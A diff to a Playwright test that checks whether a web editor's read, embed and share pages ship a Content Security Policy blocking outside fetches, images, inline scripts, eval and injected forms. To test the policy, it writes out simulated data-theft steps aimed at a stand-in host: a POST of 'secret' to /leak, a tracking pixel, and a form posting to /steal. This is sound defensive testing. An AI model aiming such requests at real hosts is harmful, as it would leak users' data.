@@ -1,16 +1,46 @@
 import { expect, test } from '@playwright/test';
+import { encodeSharePayload } from '../src/editor/share-link';
 
 const BLOCKED_ORIGIN = 'https://exfil.invalid';
 
+async function sampleDocHash(): Promise<string> {
+  const encoded = await encodeSharePayload({
+    title: 'CSP check',
+    text: '```calc\ninput x = 3 in 1..10\ny = x * 2\n```\n\nFormula: $x^2 = y + 3$\n\n:edit[Amount]{input=x} Result: :value[y]',
+    format: 'markdown',
+    view: 'rendered',
+    edit: false,
+  });
+  if (!encoded.ok) throw new Error(encoded.reason);
+  return `#doc=${encoded.payload}`;
+}
+
 for (const path of ['/read.html', '/embed.html', '/s/']) {
-  test(`${path} ships a CSP that blocks injected forms, external fetches, and inline scripts (#677)`, async ({ page }) => {
+  test(`${path} ships a CSP that blocks injected forms, external fetches, images, and inline scripts (#677)`, async ({ page }) => {
     const externalRequests: string[] = [];
     await page.route(`${BLOCKED_ORIGIN}/**`, async route => {
       externalRequests.push(route.request().url());
       await route.abort();
     });
 
-    await page.goto(path);
+    const pageViolations: string[] = [];
+    await page.addInitScript(() => {
+      const store: string[] = [];
+      (window as unknown as { __cspViolations: string[] }).__cspViolations = store;
+      document.addEventListener('securitypolicyviolation', event => {
+        store.push(event.effectiveDirective || event.violatedDirective);
+      });
+    });
+
+    const target = path === '/s/' ? path : `${path}${await sampleDocHash()}`;
+    await page.goto(target);
+
+    if (path !== '/s/') {
+      await expect(page.locator('output')).toHaveText('6');
+      pageViolations.push(...(await page.evaluate(() => (window as unknown as { __cspViolations: string[] }).__cspViolations)));
+      expect(pageViolations).toEqual([]);
+    }
+
     const meta = page.locator('meta[http-equiv="Content-Security-Policy"]');
     await expect(meta).toHaveCount(1);
     const policy = await meta.getAttribute('content');
@@ -21,10 +51,28 @@ for (const path of ['/read.html', '/embed.html', '/s/']) {
 
     const result = await page.evaluate(async origin => {
       const violations: string[] = [];
+      const waitForViolation = (matches: (directive: string) => boolean, timeoutMs = 1000) =>
+        new Promise<boolean>(resolve => {
+          if (violations.some(matches)) return resolve(true);
+          const timer = setTimeout(() => {
+            document.removeEventListener('securitypolicyviolation', onViolation);
+            resolve(false);
+          }, timeoutMs);
+          function onViolation(event: SecurityPolicyViolationEvent): void {
+            const directive = event.effectiveDirective || event.violatedDirective;
+            if (matches(directive)) {
+              clearTimeout(timer);
+              document.removeEventListener('securitypolicyviolation', onViolation);
+              resolve(true);
+            }
+          }
+          document.addEventListener('securitypolicyviolation', onViolation);
+        });
       document.addEventListener('securitypolicyviolation', event => {
         violations.push(event.effectiveDirective || event.violatedDirective);
       });
 
+      const fetchViolation = waitForViolation(d => d.startsWith('connect-src'));
       let fetchBlocked = false;
       try {
         await fetch(`${origin}/leak`, { method: 'POST', body: 'secret' });
@@ -32,10 +80,23 @@ for (const path of ['/read.html', '/embed.html', '/s/']) {
         fetchBlocked = true;
       }
 
+      const imgViolation = waitForViolation(d => d.startsWith('img-src'));
+      const img = document.createElement('img');
+      img.src = `${origin}/pixel.png`;
+      document.body.appendChild(img);
+
+      const scriptViolation = waitForViolation(d => d.startsWith('script-src'));
       const script = document.createElement('script');
       script.textContent = 'window.__cspInlineRan = true;';
       document.body.appendChild(script);
       const inlineRan = Boolean((window as unknown as { __cspInlineRan?: boolean }).__cspInlineRan);
+
+      let evalBlocked = false;
+      try {
+        (0, eval)('1 + 1');
+      } catch {
+        evalBlocked = true;
+      }
 
       const form = document.createElement('form');
       form.action = `${origin}/steal`;
@@ -47,16 +108,20 @@ for (const path of ['/read.html', '/embed.html', '/s/']) {
       document.body.appendChild(form);
       form.requestSubmit();
 
-      await new Promise(resolve => setTimeout(resolve, 150));
-      return { violations, fetchBlocked, inlineRan, stillOnPage: location.href };
+      const sawFetch = await fetchViolation;
+      const sawImg = await imgViolation;
+      const sawScript = await scriptViolation;
+
+      return { sawFetch, sawImg, sawScript, fetchBlocked, inlineRan, evalBlocked, stillOnPage: location.href };
     }, BLOCKED_ORIGIN);
 
     expect(result.fetchBlocked).toBe(true);
+    expect(result.sawFetch).toBe(true);
+    expect(result.sawImg).toBe(true);
     expect(result.inlineRan).toBe(false);
+    expect(result.sawScript).toBe(true);
+    expect(result.evalBlocked).toBe(true);
     expect(result.stillOnPage).toContain(path);
-    expect(result.violations.some(d => d.startsWith('connect-src') || d === 'default-src')).toBe(true);
-    expect(result.violations.some(d => d.startsWith('script-src') || d === 'default-src')).toBe(true);
-    expect(result.violations.some(d => d === 'form-action')).toBe(true);
     expect(externalRequests).toEqual([]);
   });
 }
